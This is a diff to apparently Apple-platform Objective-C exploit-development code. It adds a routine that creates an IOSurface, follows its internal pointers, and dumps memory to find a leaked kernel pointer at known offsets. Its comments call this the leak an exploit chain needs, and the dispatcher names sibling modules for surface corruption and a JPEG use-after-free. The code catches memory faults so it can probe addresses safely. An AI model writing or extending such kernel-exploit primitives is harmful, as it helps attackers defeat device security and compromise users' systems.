@@ -5159,6 +5159,82 @@ NSString *ModGateProbe(void) {
     return out;
 }
 
+// ---- follow the IOSurface inner struct and find the per-surface kptr -------
+// The public 27.0.1 research gives the inner-struct layout, and it explains our
+// own finding exactly: IOSurfaceCreate is the only operation that adds a
+// kernel-range value to our address space, and that value is the KERNEL POINTER
+// at inner-struct +0x058.  Our earlier probe scanned +-0x2000 bytes around the
+// IOSurfaceRef and found nothing - because the inner struct is a SEPARATE
+// allocation, reached through a userspace pointer in the object, not adjacent
+// to it.  The object dump we already have shows +0x08 = 0x144fe8c40, a pointer
+// into our own heap: that is the candidate.
+//
+// Confirmed layout to look for:
+//   +0x028 'MUTZ' magic      +0x060 'MUTZMUTZ' magic
+//   +0x058 KERNEL POINTER (non-PAC, per-surface)
+//   +0x090 allocSize, +0x098 width, +0x0a0 height, +0x0a8 bytesPerRow
+//   +0x0b8 pixelFormat (0x42475241 = 'BGRA')
+//
+// This creates a surface, follows the pointer at +0x08 (and the others in the
+// object), and dumps each target's first 0x100 bytes looking for the magics and
+// the kernel pointer.  A hit means we have a per-surface kernel pointer at a
+// known offset in a structure we can reach - the leak the chain needs.
+NSString *ModIOSurfaceInner(void) {
+    NSMutableString *out = [NSMutableString string];
+    struct sigaction sa;
+    memset(&sa, 0, sizeof sa);
+    sa.sa_handler = kptr_fault_handler;
+    sigemptyset(&sa.sa_mask);
+    sa.sa_flags = 0;
+    sigaction(SIGSEGV, &sa, NULL);
+    sigaction(SIGBUS, &sa, NULL);
+
+    NSDictionary *props = @{
+        (id)kIOSurfaceWidth: @(256), (id)kIOSurfaceHeight: @(512),
+        (id)kIOSurfaceBytesPerElement: @4,
+        (id)kIOSurfacePixelFormat: @(0x42475241)};
+    IOSurfaceRef surf = IOSurfaceCreate((__bridge CFDictionaryRef)props);
+    if (!surf) { [out appendString:@"IOSurfaceCreate failed\n"]; return out; }
+    uint64_t obj = (uint64_t)surf;
+    [out appendFormat:@"IOSurfaceRef = %#llx (w=%lu h=%lu alloc=%zu)\n",
+        (unsigned long long)obj,
+        (unsigned long)IOSurfaceGetWidth(surf),
+        (unsigned long)IOSurfaceGetHeight(surf),
+        IOSurfaceGetAllocSize(surf)];
+
+    // every userspace-looking pointer in the object's first 0x20 bytes
+    for (int slot = 1; slot < 5; slot++) {
+        uint64_t *p = (uint64_t *)(obj + slot * 8);
+        kptr_guard_armed = 1;
+        if (sigsetjmp(kptr_guard, 1) != 0) { kptr_guard_armed = 0; continue; }
+        uint64_t v = *p;
+        kptr_guard_armed = 0;
+        // a userspace heap pointer: high bits look like 0x14../0x16../0x1a..
+        if (v < 0x100000000ULL || v > 0x7f0000000000ULL) continue;
+        [out appendFormat:@"\nobject +%#x -> %#llx:\n", slot * 8,
+            (unsigned long long)v];
+        uint64_t *t = (uint64_t *)v;
+        kptr_guard_armed = 1;
+        if (sigsetjmp(kptr_guard, 1) != 0) {
+            kptr_guard_armed = 0;
+            [out appendString:@"  (unreadable)\n"];
+            continue;
+        }
+        for (int k = 0; k < 32; k++) {
+            uint64_t w = t[k];
+            [out appendFormat:@"  +%#04x  %#018llx", k * 8,
+                (unsigned long long)w];
+            if (k * 8 == 0x28 || k * 8 == 0x60)
+                [out appendString:@"   <- magic expected here"];
+            [out appendString:@"\n"];
+        }
+        kptr_guard_armed = 0;
+    }
+    CFRelease(surf);
+    [out appendString:@"iosurface inner done\n"];
+    return out;
+}
+
 NSString *ModIOTimeSyncReach(void) {
     CFMutableDictionaryRef m = IOServiceMatching("IOTimeSyncClockManager");
     io_service_t d = m ? IOServiceGetMatchingService(kIOMainPortDefault, m) : 0;   /* consumes m */
@@ -5234,6 +5310,7 @@ NSString *RunKernelPath(NSString *name) {
     if ([name hasPrefix:@"iosurf corrupt"])     return ModIOSurfaceCorrupt();
     if ([name hasPrefix:@"iosurf layout"])      return ModIOSurfaceLayout();
     if ([name hasPrefix:@"gate probe"])         return ModGateProbe();
+    if ([name hasPrefix:@"iosurf inner"])      return ModIOSurfaceInner();
     if ([name hasPrefix:@"jpeg uaf"])           return ModJPEGUAF();
     if ([name hasPrefix:@"jpeg sync"])          return ModJPEGSyncProbe();
     if ([name hasPrefix:@"jpeg stall"])         return ModJPEGStallHunt();
